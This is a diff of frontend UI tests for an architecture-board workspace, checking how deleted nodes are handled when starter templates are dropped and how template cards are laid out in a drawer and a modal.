+  it("skips pending-deleted saved node and edge IDs when dropping starter template nodes", async () => {
+    const user = userEvent.setup();
+    vi.mocked(eddClient.fetchEddBoard).mockResolvedValue(sampleBoard({
+      architecture: { template_id: "langchain_persistent", template_name: "LangGraph", agent_pattern: "persistent_event" },
+    }));
+    vi.mocked(eddClient.fetchEddTemplates).mockResolvedValue({
+      templates: [
+        {
+          id: "langchain_persistent", name: "LangGraph", agent_pattern: "persistent_event", summary: "Graph",
+          suggested_nodes: [
+            { id: "agent-1", label: "Re-added Agent", kind: "agent" },
+            { id: "agent-checkpointer", label: "Checkpointer", kind: "data_store" },
+          ],
+          suggested_edges: [
+            { id: "e-1", source: "agent-1", target: "stripe-db", kind: "reads_writes", label: "re-added edge" },
+          ],
+        },
+      ],
+    });
+
+    renderWorkspace();
+    const nodesRegion = await screen.findByRole("region", { name: "Board nodes" });
+    await user.click(within(nodesRegion).getByRole("button", { name: "Delete node Checkout Agent" }));
+    expect(within(nodesRegion).queryByLabelText("Node label for agent-1")).not.toBeInTheDocument();
+
+    await user.click(screen.getByRole("button", { name: /LangGraph/ }));
+    const drawer = within(await screen.findByRole("region", { name: "Agent Architecture and Model Track" }));
+    await user.click(await drawer.findByRole("button", { name: "Drop starter agent on board" }));
+
+    expect(within(screen.getByRole("region", { name: "Board nodes" })).getByLabelText("Node label for agent-checkpointer")).toBeVisible();
+    expect(within(screen.getByRole("region", { name: "Board nodes" })).queryByLabelText("Node label for agent-1")).not.toBeInTheDocument();
+  });
+
+  it("renders architecture template cards inside shared TileGrid and Tile in both drawer and modal", async () => {
+    const user = userEvent.setup();
+    renderWorkspace();
+    await screen.findByLabelText("Node label for agent-1");
+
+    await user.click(screen.getByRole("button", { name: /Pattern: TBD/ }));
+    const drawer = within(await screen.findByRole("region", { name: "Agent Architecture and Model Track" }));
+    const drawerTiles = await drawer.findAllByRole("article");
+    expect(drawerTiles).toHaveLength(2);
+    expect(drawerTiles[0]!.parentElement).toHaveClass("grid-cols-[repeat(auto-fill,minmax(min(100%,20rem),1fr))]");
+    expect(drawerTiles[0]).toHaveClass("surface-card", "max-w-[28rem]");
+
+    await user.click(screen.getByRole("button", { name: "New board" }));
+    const modal = within(await screen.findByRole("dialog", { name: "New EDD board" }));
+    const modalTiles = await modal.findAllByRole("article");
+    expect(modalTiles).toHaveLength(2);
+    expect(modalTiles[0]!.parentElement).toHaveClass("grid-cols-[repeat(auto-fill,minmax(min(100%,20rem),1fr))]");
+    expect(modalTiles[0]).toHaveClass("surface-card", "max-w-[28rem]");
   });
 });
 
@@ -2162,7 +2438,7 @@ const MARK_STATES: Record<string, () => Promise<unknown>> = {
   },
   "board read": () => {
     renderWorkspace();
-    return screen.findByDisplayValue("Primary checkout");
+    return screen.findByLabelText("Node label for agent-1");
   },
 };
 
